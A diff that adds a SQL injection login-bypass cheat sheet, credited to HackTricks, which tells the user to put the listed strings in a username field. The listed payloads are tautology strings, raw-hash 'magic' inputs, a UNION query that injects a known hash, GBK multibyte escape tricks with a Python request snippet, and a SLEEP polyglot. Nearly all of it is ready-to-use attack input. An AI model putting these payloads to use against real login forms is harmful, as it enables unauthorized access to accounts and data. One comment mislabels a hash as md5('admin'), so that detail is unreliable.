@@ -1,0 +1,28 @@
+# SQLi authentication bypass. Source: HackTricks. Use login-bypass strings as the USERNAME; password Pass1234.
+
+## Classic login bypass (username field)
+' or '1'='1
+' or 1=1-- -
+admin'-- -
+admin' #
+' or '1'='1'-- -
+") or ("1"="1
+' or 1=1 limit 1-- -
+
+## Raw-hash bypass (when: pass = '".md5($password,true)."')  -> these inputs hash to SQL-ish bytes
+ffifdyop            # md5("ffifdyop",true) -> 'or'6...  => bypass
+3fDf                # sha1("3fDf",true) -> ...'='...
+
+## Injected-hash bypass (UNION a known username+hash; here md5 of a password you know)
+admin' AND 1=0 UNION ALL SELECT 'admin', '81dc9bdb52d04dc20036dbd8313ed055'-- -   # 81dc... = md5("admin")
+
+## GBK / multibyte (when ' is escaped to \', a lead byte eats the backslash)
+%A8%27 OR 1=1;-- 2
+%8C%A8%27 OR 1=1-- 2
+%bf' or 1=1 -- -
+# python:
+#   data = {"login": chr(0xbf)+chr(0x27)+"OR 1=1 #", "password":"test"}
+#   requests.post(url, data=data, cookies={...})
+
+## Polyglot (multi-context)
+SLEEP(1) /*' or SLEEP(1) or '" or SLEEP(1) or "*/
